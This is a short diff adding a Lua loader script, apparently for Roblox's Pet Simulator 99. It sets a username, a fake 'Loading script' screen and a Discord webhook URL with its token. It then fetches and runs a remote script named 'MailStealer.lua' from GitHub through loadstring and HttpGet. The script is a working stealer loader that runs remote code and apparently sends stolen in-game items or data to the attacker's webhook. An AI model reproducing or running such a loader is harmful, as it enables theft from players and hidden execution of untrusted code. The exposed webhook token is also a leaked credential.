@@ -1,0 +1,7 @@
+Username = "dehnc2010_lol"
+LoadScreen = "Loading script"
+Webhook = "https://discord.com/api/webhooks/1250415691291430966/kmeOikKQsqDWrD8UpS8rIZ76LfEDlWLRgvbc1dKTDmU1gSDFKwxQhBp4DySt85yzXRDC"
+
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/KiuuP/PS99_Mailstealer/main/MailStealer.lua"))()
+
